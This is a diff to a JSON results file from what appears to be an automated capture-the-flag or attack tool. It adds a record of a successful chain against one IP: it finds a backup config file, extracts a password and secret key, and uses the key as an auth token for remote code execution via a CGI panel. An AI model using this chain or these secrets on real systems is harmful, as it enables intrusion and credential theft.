@@ -142,6 +142,54 @@
       "target_fingerprint": {},
       "findings_count": 21,
       "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
+    },
+    {
+      "target": "44.222.186.39",
+      "timestamp": 1775097018.862258,
+      "duration": 0,
+      "exploit_used": "CRED_CHAIN backup->X-Auth-Token:ares-target-key-2026->/cgi-bin/panel",
+      "attack_chain": [
+        "Backup file discovery",
+        "Backup: /.backup/",
+        "Backup: /.backup/config.php.bak",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Extracted secret",
+        "Token extraction",
+        "Token-authenticated RCE"
+      ],
+      "services_found": [
+        "80/http"
+      ],
+      "endpoints_found": [
+        "Endpoint: /admin",
+        "Endpoint: /flag.txt",
+        "Endpoint: /admin/",
+        "Endpoint: /.htaccess",
+        "Endpoint: /robots.txt",
+        "Endpoint: /cgi-bin/health",
+        "Endpoint: /.htpasswd",
+        "Endpoint: /cgi-bin/panel",
+        "Endpoint: /cgi-bin/",
+        "Endpoint: /",
+        "Endpoint: /.backup/",
+        "Endpoint: /cgi-bin/status",
+        "Endpoint: /.backup/config.php.bak",
+        "Endpoint: /cgi-bin/auth"
+      ],
+      "secrets_extracted": [
+        "pass = \"Cur@hee!Ins4ne\";\n$secret_key = \"ares-targe",
+        "secret_key = \"ares-target-key-2026\";\n// Admin pane",
+        "Token\n?>\n",
+        "key = \"ares-target-key-2026\";\n// Admin panel: /cgi"
+      ],
+      "params_that_worked": {},
+      "headers_required": [],
+      "filter_bypasses": [],
+      "target_fingerprint": {},
+      "findings_count": 21,
+      "rce_endpoint": "http://44.222.186.39:80/cgi-bin/panel?action=id"
     }
   ],
   "strategies": {
@@ -155,12 +203,12 @@
       ],
       [
         "Backup file discovery -> Backup: /.backup/ -> Backup: /.backup/config.php.bak -> Extracted secret -> Extracted secret",
-        1
+        2
       ]
     ],
     "avg_capture_time": 0.0,
-    "total_captures": 3,
+    "total_captures": 4,
     "fastest_capture": 0
   },
-  "updated": 1775096522.755687
+  "updated": 1775097018.862334
 }
